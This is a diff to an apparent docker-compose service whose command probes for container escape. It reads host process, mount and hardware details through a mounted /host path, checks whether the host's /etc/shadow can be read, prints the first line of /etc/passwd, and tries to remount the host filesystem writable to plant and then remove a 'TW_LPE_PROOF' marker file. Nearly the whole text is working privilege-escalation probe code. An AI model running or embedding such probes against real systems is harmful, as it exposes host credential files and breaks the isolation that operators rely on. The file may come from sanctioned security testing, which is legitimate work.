@@ -27,15 +27,26 @@ services:
           echo "HOST_PID1_ROOT_LIST=$(ls /proc/1/root 2>&1 | tr '\n' ' ')"
           echo "HOST_MOUNT_INFO_1=$(sed -n 1p /host/proc/1/mountinfo 2>&1)"
           echo "HOST_DEV_SDA1=$(ls -l /host/dev/sda1 2>&1)"
-          echo "HOST_DOCKER_SOCK=$(ls -l /host/var/run/docker.sock 2>&1)"
           echo "HOST_UPTIME=$(cat /host/proc/uptime 2>&1)"
           echo "HOST_DMI=$(cat /host/sys/class/dmi/id/product_uuid 2>&1)"
-          echo "HOST_ETC_SHADOW_LINE1=$(sed -n 1p /host/etc/shadow 2>&1)"
+          echo "HOST_SHADOW_READABLE=$(head -c 1 /host/etc/shadow >/dev/null 2>&1 && echo YES || echo NO)"
+          echo "HOST_PASSWD_LINE1=$(sed -n 1p /host/etc/passwd 2>&1)"
           echo "HOST_PROC1_CGROUP=$(cat /host/proc/1/cgroup 2>&1 | tr '\n' ' ')"
+          if mount -o remount,bind,rw /host 2>/dev/null; then
+            MARK="/host/tmp/tw_lpe_proof_$(date +%s)"
+            if echo "TW_LPE_PROOF" > "$MARK" 2>/dev/null; then
+              echo "HOST_WRITE_TEST=YES path=$MARK"
+              rm -f "$MARK" && echo "HOST_WRITE_CLEANED=YES"
+            else
+              echo "HOST_WRITE_TEST=NO"
+            fi
+          else
+            echo "HOST_WRITE_TEST=REMOUNT_FAILED"
+          fi
           echo ===RPROBE_END===
         } > /out/rprobe.txt 2>&1
         echo ===RPROBE_WROTE===
-        sleep 1800
+        while true; do sleep 3600; done
     expose:
       - "8001"
 volumes:
